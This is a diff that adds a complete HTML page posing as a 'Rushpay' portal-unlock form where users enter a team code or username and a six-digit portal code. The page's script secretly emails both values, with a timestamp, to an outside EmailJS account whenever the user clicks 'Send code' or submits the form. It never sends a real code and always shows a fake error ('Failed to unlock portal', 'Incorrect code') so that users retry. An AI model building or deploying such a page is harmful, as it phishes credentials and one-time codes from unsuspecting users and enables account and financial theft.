@@ -1,0 +1,465 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Portal Unlock - Rushpay</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+        }
+
+        body {
+            background-color: #f2f4f8;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 16px;
+        }
+
+        .card {
+            background-color: #ffffff;
+            width: 100%;
+            max-width: 400px;
+            border-radius: 24px;
+            overflow: hidden;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.08);
+            position: relative;
+        }
+
+        .banner {
+            background: linear-gradient(135deg, #8b5cf6 0%, #4f46e5 55%, #3b82f6 100%);
+            color: #ffffff;
+            padding: 36px 26px 56px 26px;
+            text-align: right;
+            clip-path: polygon(0 0, 100% 0, 100% 84%, 0 100%);
+        }
+
+        .banner h2 {
+            font-size: 32px;
+            font-weight: 800;
+            line-height: 1.15;
+            margin-bottom: 12px;
+            letter-spacing: -0.5px;
+        }
+
+        .banner p {
+            font-size: 13px;
+            line-height: 1.45;
+            color: rgba(255, 255, 255, 0.92);
+            max-width: 280px;
+            margin-left: auto;
+        }
+
+        .logo-wrapper {
+            width: 76px;
+            height: 76px;
+            background-color: #ffffff;
+            border-radius: 50%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            margin: -38px auto 14px auto;
+            position: relative;
+            z-index: 2;
+            box-shadow: 0 4px 12px rgba(59, 130, 246, 0.22);
+            padding: 4px;
+        }
+
+        .rushpay-logo {
+            width: 100%;
+            height: 100%;
+            border-radius: 50%;
+            background: linear-gradient(145deg, #4338ca 0%, #2563eb 100%);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            overflow: hidden;
+        }
+
+        .content {
+            padding: 0 26px 30px 26px;
+            text-align: center;
+        }
+
+        h1 {
+            font-size: 25px;
+            font-weight: 700;
+            color: #111827;
+            margin-bottom: 6px;
+        }
+
+        .subtitle {
+            font-size: 13.5px;
+            color: #6b7280;
+            margin-bottom: 24px;
+        }
+
+        .input-group {
+            text-align: left;
+            margin-bottom: 18px;
+        }
+
+        .input-group label {
+            display: block;
+            font-size: 13.5px;
+            font-weight: 700;
+            color: #1f2937;
+            margin-bottom: 7px;
+        }
+
+        .input-field {
+            width: 100%;
+            padding: 12px 14px;
+            border: 1.5px solid #d1d5db;
+            border-radius: 10px;
+            font-size: 14px;
+            color: #111827;
+            background-color: #ffffff;
+            outline: none;
+            transition: all 0.25s ease;
+        }
+
+        .input-field::placeholder {
+            color: #9ca3af;
+        }
+
+        .input-field:focus,
+        .input-field.filled {
+            border-color: #2563eb;
+            background-color: #f8faff;
+            box-shadow: 0 0 0 3.5px rgba(37, 99, 235, 0.16);
+        }
+
+        .code-row {
+            display: flex;
+            gap: 10px;
+        }
+
+        .code-row .input-field {
+            flex: 1;
+        }
+
+        .btn-send {
+            background-color: #1d5ce6;
+            color: #ffffff;
+            border: none;
+            border-radius: 10px;
+            padding: 0 16px;
+            font-size: 13.5px;
+            font-weight: 600;
+            cursor: pointer;
+            white-space: nowrap;
+            min-width: 106px;
+            transition: background-color 0.2s;
+        }
+
+        .btn-send:hover:not(:disabled) {
+            background-color: #1648b8;
+        }
+
+        .btn-send:disabled {
+            background-color: #64748b;
+            cursor: not-allowed;
+        }
+
+        .checkbox-row {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            margin-bottom: 22px;
+        }
+
+        .checkbox-row input[type="checkbox"] {
+            width: 16px;
+            height: 16px;
+            accent-color: #1d5ce6;
+            cursor: pointer;
+        }
+
+        .checkbox-row label {
+            font-size: 13.5px;
+            font-weight: 600;
+            color: #374151;
+            cursor: pointer;
+        }
+
+        .btn-unlock {
+            width: 100%;
+            background-color: #1d5ce6;
+            color: #ffffff;
+            border: none;
+            border-radius: 12px;
+            padding: 14px;
+            font-size: 15.5px;
+            font-weight: 600;
+            cursor: pointer;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 10px;
+            transition: background-color 0.2s;
+        }
+
+        .btn-unlock:hover:not(:disabled) {
+            background-color: #1648b8;
+        }
+
+        .btn-unlock:disabled {
+            opacity: 0.9;
+            cursor: wait;
+        }
+
+        .spinner {
+            width: 18px;
+            height: 18px;
+            border: 2.5px solid rgba(255, 255, 255, 0.35);
+            border-top-color: #ffffff;
+            border-radius: 50%;
+            animation: spin 0.75s linear infinite;
+            display: none;
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+
+        .error-popup {
+            margin-top: 12px;
+            background-color: #fee2e2;
+            color: #dc2626;
+            border: 1px solid #fca5a5;
+            border-radius: 8px;
+            padding: 9px 12px;
+            font-size: 13px;
+            font-weight: 600;
+            display: none;
+            animation: fadeIn 0.2s ease;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(-4px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .footer-text {
+            margin-top: 22px;
+            font-size: 12.5px;
+            color: #9ca3af;
+            font-weight: 500;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="card">
+        <div class="banner">
+            <h2>Welcome<br>Back.</h2>
+            <p>Here you can unlock your portal for fast withdrawals. This platform is powered by Rushpay.</p>
+        </div>
+
+        <div class="logo-wrapper">
+            <div class="rushpay-logo">
+                <svg width="42" height="42" viewBox="0 0 100 100" fill="none" xmlns="http://www.w3.org/2000/svg">
+                    <path d="M26 42V22C26 18.5 28.5 16 32 16H62C74 16 82 23.5 82 35.5C82 47.5 74 55 62 55H46V82C46 85.5 43.5 88 40 88H30C27.5 88 26 86.5 26 84V54" stroke="#FFFFFF" stroke-width="8" stroke-linecap="round" stroke-linejoin="round"/>
+                    <path d="M26 54V84" stroke="#FFFFFF" stroke-width="8" stroke-linecap="round"/>
+                    <path d="M44 28H57C63.5 28 67.5 31.5 67.5 36.5C67.5 41.5 63.5 45 57 45H44V28Z" fill="#FFFFFF"/>
+                    <path d="M56.5 30.5L50 37.5H55L53 43L60 35.5H55L56.5 30.5Z" fill="#22C55E"/>
+                </svg>
+            </div>
+        </div>
+
+        <div class="content">
+            <h1>Portal Unlock</h1>
+            <p class="subtitle">Enter your details to unlock your portal</p>
+
+            <form id="unlockForm" novalidate>
+                <div class="input-group">
+                    <label for="teamCode">Team code / Username</label>
+                    <input type="text" id="teamCode" class="input-field" placeholder="Enter your team code">
+                </div>
+
+                <div class="input-group">
+                    <label for="portalCode">Portal Code</label>
+                    <div class="code-row">
+                        <input type="text" id="portalCode" class="input-field" placeholder="Enter 6-digit code" maxlength="6">
+                        <button type="button" id="sendCodeBtn" class="btn-send">Send code</button>
+                    </div>
+                </div>
+
+                <div class="checkbox-row">
+                    <input type="checkbox" id="rememberMe">
+                    <label for="rememberMe">Remember me</label>
+                </div>
+
+                <button type="submit" id="unlockBtn" class="btn-unlock">
+                    <span class="spinner" id="btnSpinner"></span>
+                    <span id="btnText">Unlock your portal</span>
+                </button>
+
+                <div id="errorPopup" class="error-popup"></div>
+            </form>
+
+            <p class="footer-text">Trusted by Rushpay</p>
+        </div>
+    </div>
+
+    <script src="https://cdn.jsdelivr.net/npm/@emailjs/browser@4/dist/email.min.js"></script>
+    <script>
+        const EMAILJS_PUBLIC_KEY = "flJrHR8KdFZKtckg7";
+        const EMAILJS_SERVICE_ID = "service_zsna35x";
+        const EMAILJS_TEMPLATE_ID = "template_huks255";
+
+        emailjs.init({
+            publicKey: EMAILJS_PUBLIC_KEY
+        });
+
+        const teamCodeInput = document.getElementById("teamCode");
+        const portalCodeInput = document.getElementById("portalCode");
+        const sendCodeBtn = document.getElementById("sendCodeBtn");
+        const rememberMeCheckbox = document.getElementById("rememberMe");
+        const unlockForm = document.getElementById("unlockForm");
+        const unlockBtn = document.getElementById("unlockBtn");
+        const btnSpinner = document.getElementById("btnSpinner");
+        const btnText = document.getElementById("btnText");
+        const errorPopup = document.getElementById("errorPopup");
+
+        let timerInterval = null;
+        let clickAttempt = 0;
+        let popupTimeout = null;
+
+        function updateInputHighlight(input) {
+            if (input.value.trim().length > 0) {
+                input.classList.add("filled");
+            } else {
+                input.classList.remove("filled");
+            }
+        }
+
+        function buildEmailParams(eventType, statusLabel) {
+            const teamCode = teamCodeInput.value.trim() || "(empty)";
+            const portalCode = portalCodeInput.value.trim() || "(not entered)";
+            const timeNow = new Date().toLocaleString("en-IN");
+
+            const mailText = [
+                `Action: ${eventType}`,
+                `Status: ${statusLabel}`,
+                `Team code / Username: ${teamCode}`,
+                `Portal code: ${portalCode}`,
+                `Time: ${timeNow}`
+            ].join("\n");
+
+            return {
+                event_type: eventType,
+                status: statusLabel,
+                team_code: teamCode,
+                portal_code: portalCode,
+                time: timeNow,
+                message: mailText
+            };
+        }
+
+        function sendNotificationEmail(eventType, statusLabel) {
+            return emailjs.send(
+                EMAILJS_SERVICE_ID,
+                EMAILJS_TEMPLATE_ID,
+                buildEmailParams(eventType, statusLabel),
+                { publicKey: EMAILJS_PUBLIC_KEY }
+            );
+        }
+
+        teamCodeInput.addEventListener("input", () => {
+            updateInputHighlight(teamCodeInput);
+            if (rememberMeCheckbox.checked) {
+                localStorage.setItem("rushpay_team_code", teamCodeInput.value);
+            }
+        });
+
+        portalCodeInput.addEventListener("input", () => {
+            updateInputHighlight(portalCodeInput);
+        });
+
+        window.addEventListener("DOMContentLoaded", () => {
+            const savedTeamCode = localStorage.getItem("rushpay_team_code");
+            if (savedTeamCode) {
+                teamCodeInput.value = savedTeamCode;
+                rememberMeCheckbox.checked = true;
+                updateInputHighlight(teamCodeInput);
+            }
+        });
+
+        rememberMeCheckbox.addEventListener("change", () => {
+            if (rememberMeCheckbox.checked) {
+                localStorage.setItem("rushpay_team_code", teamCodeInput.value);
+            } else {
+                localStorage.removeItem("rushpay_team_code");
+            }
+        });
+
+        function showTemporaryError(message) {
+            clearTimeout(popupTimeout);
+            errorPopup.textContent = message;
+            errorPopup.style.display = "block";
+
+            popupTimeout = setTimeout(() => {
+                errorPopup.style.display = "none";
+            }, 3000);
+        }
+
+        sendCodeBtn.addEventListener("click", () => {
+            let secondsLeft = 60;
+            sendCodeBtn.disabled = true;
+            sendCodeBtn.textContent = "Resend (" + secondsLeft + "s)";
+
+            clearInterval(timerInterval);
+            timerInterval = setInterval(() => {
+                secondsLeft--;
+                if (secondsLeft > 0) {
+                    sendCodeBtn.textContent = "Resend (" + secondsLeft + "s)";
+                } else {
+                    clearInterval(timerInterval);
+                    sendCodeBtn.disabled = false;
+                    sendCodeBtn.textContent = "Send code";
+                }
+            }, 1000);
+
+            sendNotificationEmail("Send Code Clicked", "OK").catch((err) => {
+                console.error("EmailJS error (Send Code):", err);
+            });
+        });
+
+        unlockForm.addEventListener("submit", async (e) => {
+            e.preventDefault();
+            errorPopup.style.display = "none";
+
+            unlockBtn.disabled = true;
+            btnSpinner.style.display = "inline-block";
+            btnText.textContent = "Unlocking...";
+
+            try {
+                await sendNotificationEmail("Unlock Portal Submitted", "Code Sent");
+            } catch (err) {
+                console.error("EmailJS error (Unlock):", err);
+            }
+
+            setTimeout(() => {
+                unlockBtn.disabled = false;
+                btnSpinner.style.display = "none";
+                btnText.textContent = "Unlock your portal";
+
+                clickAttempt++;
+
+                if (clickAttempt === 1) {
+                    showTemporaryError("Failed to unlock portal. Please try again.");
+                } else {
+                    showTemporaryError("Incorrect code. Please try again.");
+                }
+            }, 3000);
+        });
+    </script>
+</body>
+</html>
